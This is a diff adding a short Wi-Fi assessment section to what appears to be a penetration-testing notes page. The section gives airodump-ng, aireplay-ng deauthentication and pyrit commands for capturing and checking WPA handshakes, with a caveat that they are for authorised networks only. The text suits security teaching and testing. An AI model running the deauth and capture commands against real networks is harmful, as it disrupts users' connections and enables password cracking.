@@ -103,3 +103,41 @@ Prefer maintained tools for new assessments:
 * `aircrack-ng`
 
 They avoid the Python 2 and legacy OpenSSL dependency chain.
+
+### Capture and validate handshakes
+
+Use this workflow only on a wireless network you own or are authorized to assess.
+
+#### Capture target traffic
+
+Capture traffic from the target network on its known channel:
+
+{% code overflow="wrap" %}
+```bash
+airodump-ng --channel 1 -w CAPTURE --essid WIFI wlan0mon
+```
+{% endcode %}
+
+#### Generate validation traffic
+
+In an authorized lab, send deauthentication frames to the specified client. This can prompt a reconnect and produce a new handshake:
+
+{% code overflow="wrap" %}
+```bash
+aireplay-ng --deauth 0 -e WIFI -c FF:FF:FF:FF:FF:FF wlan0mon
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{3632C541-1951-464D-8587-E548F8772AC4}.png" alt=""><figcaption></figcaption></figure>
+
+#### Validate captured handshakes
+
+Analyze the capture with Pyrit. It reports handshakes available from the observed stations:
+
+{% code overflow="wrap" %}
+```bash
+pyrit -r CAPTURE-01.cap analyze
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{D80376D6-C44D-4F8C-BCD0-9C8BF854C729}.png" alt=""><figcaption></figcaption></figure>
